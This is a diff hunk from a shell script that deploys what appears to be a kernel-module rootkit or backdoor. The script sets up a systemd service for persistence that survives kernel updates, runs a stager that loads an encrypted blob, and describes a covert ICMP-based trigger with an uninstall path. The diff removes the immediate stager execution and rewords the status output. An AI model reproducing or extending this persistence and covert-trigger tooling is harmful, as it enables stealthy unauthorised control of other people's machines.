@@ -71,13 +71,8 @@ SVCEOF
     echo "[+] systemd service: ${SVC_FILE}"
     echo "[+] update-resilience: systemctl enable survives kernel updates"
 
-    # Also run stager now (load module immediately without reboot)
-    "$PAYLOAD_DIR/stager" "$PAYLOAD_DIR/blob.bin" 2>/dev/null \
-        && echo "[+] module loaded" \
-        || echo "[*] module will load on next boot (after sshd starts)"
-
     echo ""
-    echo "[+] DEPLOYED (systemd: loads after sshd — SSH accessible with module loaded)"
+    echo "[+] DEPLOYED (systemd: loads after sshd on reboot — SSH accessible)"
     echo "[i] trigger: ICMP seq from config.mk + encrypted payload (scripts/trigger.py)"
     echo "[i] uninstall: sudo bash persist/uninstall.sh"
     exit 0
